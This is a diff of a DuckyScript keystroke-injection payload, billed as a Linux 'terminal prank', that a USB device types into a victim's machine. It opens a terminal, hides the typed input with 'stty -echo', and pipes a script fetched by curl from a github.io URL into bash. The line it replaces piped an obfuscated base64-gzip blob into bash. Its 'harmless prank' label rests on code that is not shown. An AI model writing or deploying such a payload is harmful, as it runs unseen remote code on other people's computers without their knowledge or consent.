@@ -1,11 +1,11 @@
 REM DarkSecLabz terminal prank (Linux)
-REM Ghost-types a compressed takeover, then clears into the art.
+REM Uses a short Pages-hosted script, so the target never types the whole art.
 REM Authorized use only. Harmless visual prank.
 DELAY 1000
 CTRL ALT t
 DELAY 1500
-STRING clear; printf '\033[1;36m[*] establishing secure channel...\033[0m\n'; stty -echo
+STRING clear; stty -echo
 ENTER
 DELAY 300
-STRING echo H4sIAAAAAAAC/71UW0+DMBh93684Gg3eO0fwwWmMlz2YeUnUxMRhCBlViBQWyjQz+/F+LTAgohJj7JLvfs6hpWwccjfpTJIgSp9g2F3THB31rNCol3b7piUOf7M0vCvs6DPjnliVZRsGaDm0tK0mOnBKX6SoT+piKxmmSG1G0bxMGHNU6DBtncIyPV9OritF1kaGFb85gclpsq0DwM4EM/aMP7fZpFLQiBYqBa86gDm5LTgZT/7wLPMVm0+yXJ21OTOmz1ZBiFi50uq6tnYlLiadhbDD/uFOWX3TFMjXPQa4wCmucUkRcEcRcIZj3GCIW6qdUv8YJ3goIDmz0YcMOZ+gu9OzSo1Et3vDUsz6T7G/2FnTd7grRkuPeR/uNPXjJHjnHtzxmEuJOApnzZ/vaGMBC2PXC6JneG7yAhF705DL5o1hp1bvo0WjSb4nRpsLeT+WKW1yH3Rt6b4ur6ypSuQKvr78PXIqeVJHvvmxK4KfcC88iXhYxU2VHLZl8hM0DWiuJum5acOD1u7XN+/3GleUnZMdVKa/euH07+4bHZmmM/CxH+MAzOOvjPLOByFhJRMMBgAA | base64 -d | gzip -d | bash
+STRING command -v curl>/dev/null&&curl -fsSL https://sinXne0.github.io/cinder-field-console/darkseclabz.sh|bash;stty echo</dev/tty
 ENTER
